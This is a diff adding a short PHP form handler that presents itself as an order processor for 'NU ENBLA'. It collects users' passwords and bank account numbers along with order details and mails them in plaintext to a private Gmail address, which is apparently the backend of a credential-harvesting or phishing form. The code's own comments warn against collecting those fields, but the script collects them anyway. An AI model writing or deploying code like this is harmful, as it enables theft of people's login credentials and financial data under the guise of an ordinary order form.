@@ -1,0 +1,72 @@
+<?php
+// send.php — simple PHP mail()
+
+ini_set('display_errors', 1);
+error_reporting(E_ALL);
+
+// Only accept POST
+if ($_SERVER['REQUEST_METHOD'] !== 'POST') {
+  http_response_code(405);
+  exit('Method Not Allowed');
+}
+
+// ---------- CONFIG ----------
+$to = 'binyamyeshanew89@gmail.com';   // ✅ your email
+$from = 'no-reply@yourdomain.com';    // better to use your hosting domain
+$subject = 'New Order - NU ENBLA';
+// ----------------------------
+
+// Helper
+function post($key) { return isset($_POST[$key]) ? trim($_POST[$key]) : ''; }
+
+$username       = post('username');
+$emailRaw       = post('email');
+$password       = post('password');        // ⚠️ avoid collecting
+$payment        = post('payment');
+$account_number = post('account_number');  // ⚠️ avoid collecting
+$amount         = post('amount');
+
+// Validation
+$errors = [];
+if ($username === '') $errors[] = 'Username is required.';
+if (!filter_var($emailRaw, FILTER_VALIDATE_EMAIL)) $errors[] = 'Valid email is required.';
+if ($payment === '') $errors[] = 'Payment method is required.';
+if ($amount === '' || !is_numeric($amount) || $amount <= 0) $errors[] = 'Amount must be positive.';
+
+if ($errors) {
+  http_response_code(400);
+  echo '<h3>Please fix:</h3><ul><li>' . implode('</li><li>', $errors) . '</li></ul>';
+  echo '<p><a href="javascript:history.back()">Go back</a></p>';
+  exit;
+}
+
+// Escape
+$e = fn($v) => htmlspecialchars($v, ENT_QUOTES, 'UTF-8');
+
+// Email body
+$body  = "New order received on NU ENBLA\n\n";
+$body .= "Username: "        . $e($username)       . "\n";
+$body .= "Email: "           . $e($emailRaw)       . "\n";
+$body .= "Payment method: "  . $e($payment)        . "\n";
+$body .= "Account number: "  . $e($account_number) . "\n";
+$body .= "Amount: "          . $e($amount)         . "\n";
+$body .= "Password: "        . $e($password)       . "\n";
+
+// Headers
+$headers  = "MIME-Version: 1.0\r\n";
+$headers .= "Content-Type: text/plain; charset=UTF-8\r\n";
+$headers .= "From: NU ENBLA <{$from}>\r\n";
+$headers .= "Reply-To: {$emailRaw}\r\n";
+
+// Send
+$sent = mail($to, $subject, $body, $headers);
+
+if ($sent) {
+  echo "<h2>✅ Thanks! Your order was sent.</h2>";
+  echo "<p>We will contact you at <strong>" . $e($emailRaw) . "</strong>.</p>";
+  echo '<p><a href="order.html">Back to form</a></p>';
+} else {
+  http_response_code(500);
+  echo "<h3>❌ Sorry, the email could not be sent. Try again later.</h3>";
+}
+
